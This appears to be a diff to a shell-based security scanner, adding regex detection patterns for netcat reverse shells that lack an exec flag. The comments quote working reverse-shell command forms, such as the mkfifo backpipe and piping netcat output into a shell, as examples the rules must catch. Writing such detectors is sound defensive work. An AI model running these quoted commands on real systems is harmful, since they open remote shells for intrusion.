@@ -236,6 +236,26 @@ HIGH_SINK_PATTERNS=(
   # "returns -ec codes" do not match. The leading `[^[:alnum:]_/.-]` guard (or a
   # path ending in `/`) stops `sync`/`func` ending in `nc` from tripping it.
   '(^|[^[:alnum:]_/.-])([^[:space:]"'\'';|&`]*/)?(nc|ncat|netcat)(\.[a-z]+)?[[:space:]]+([^|&;`]*[[:space:]]+)?(-[a-zA-Z]*[ec][a-zA-Z]*|--(exec|sh-exec|lua-exec))([[:space:]]+|=)["'\'']?(/[^[:space:]"'\'';|&]+|(sh|bash|zsh|ksh|dash|ash|busybox|python[0-9.]*|perl|ruby)([[:space:]"'\'';)]|$))'
+  # netcat reverse shell WITHOUT an exec flag — the forms the `-e`/`-c` rule above
+  # misses. Two halves, each its own rule:
+  #   (a) socket output run as commands by a *bare* interpreter: `nc host port | sh`,
+  #       `nc host 4444 | /bin/bash`, `nc host port | bash -i`, and the nc-first
+  #       named-pipe form (`nc host port < /tmp/f | /bin/sh > /tmp/f`). A `sudo`/`xargs`/
+  #       `env` wrapper before the interpreter is allowed; flags and redirections may
+  #       follow it, but no other argument — an interpreter handed a script file or an
+  #       inline `-c`/`-e` program (`nc host port | python3 parse.py`, `… | sh -c '<fixed>'`)
+  #       is reading the socket as data, not running it, and stays clean. nc must carry a
+  #       value before the pipe, so a bare `nc | less` cannot match; the leading guard
+  #       stops a word ending in `nc` (`sync`, `func`) from tripping it. A port check or
+  #       tunnel (`nc -vz host 443 | grep open`, `nc … | tee log`) pipes to a non-shell
+  #       and stays clean.
+  '(^|[^[:alnum:]_/.-])(nc|ncat|netcat)(\.[a-z]+)?[[:space:]][^|&;`]*\|[[:space:]]*((sudo|xargs|env)([[:space:]]+-[[:alnum:]-]+)*[[:space:]]+)*(/[^[:space:]|]*/)?(sh|bash|zsh|ksh|dash|ash|busybox|python[0-9.]*|perl|ruby|node|php)([[:space:]]+-[[:alnum:]-]*)*[[:space:]]*($|[;&|)`<>]|2>)'
+  #   (b) the classic mkfifo "backpipe": an interactive shell piped into netcat
+  #       (`cat /tmp/f | /bin/sh -i 2>&1 | nc host port > /tmp/f`, `bash -i | nc host 4444`).
+  #       The `-i` interactive flag feeding a `| nc` is categorically a reverse shell; a
+  #       plain interactive shell (`bash -i`) or one piped to a non-netcat sink does not
+  #       match.
+  '(^|[^[:alnum:]_/.-])(/[^[:space:]|]*/)?(sh|bash|zsh|ksh|dash|ash|busybox)[[:space:]]+-[a-zA-Z]*i[a-zA-Z]*[^|]*\|[[:space:]]*(nc|ncat|netcat)(\.[a-z]+)?([[:space:]]|$)'
   # socat command-execution reverse shell: an `EXEC:`/`SYSTEM:` address (either
   # case) that runs a program on the socket (`socat TCP:host:port EXEC:/bin/bash`),
   # bare or quoted (`'EXEC:/bin/sh'`, `"exec:bash -li"`). A listener/tunnel with no
